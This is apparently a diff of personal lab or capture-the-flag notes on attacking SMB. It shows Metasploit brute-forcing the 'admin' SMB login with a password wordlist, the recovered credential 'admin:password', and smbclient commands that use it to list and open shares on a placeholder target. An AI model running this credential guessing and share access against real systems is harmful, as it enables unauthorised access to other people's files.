@@ -31,3 +31,10 @@ msf>use 1
 msf>set SMBUser admin
 msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
 msf>set STOP_ON_SUCCESS true
+Terminal Output: Success'.\admin:password'
+
+//We try to access smbclient with previous credentials and listing sharenames(listing).
+>smbclient -L \\\\<TARGET>\\ -U admin //Listing shares
+//Now we can also try to access sharing files.
+>smbclient \\\\<TARGET>\\public -U admin
+>smbclient \\\\<TARGET>\\john -U admin
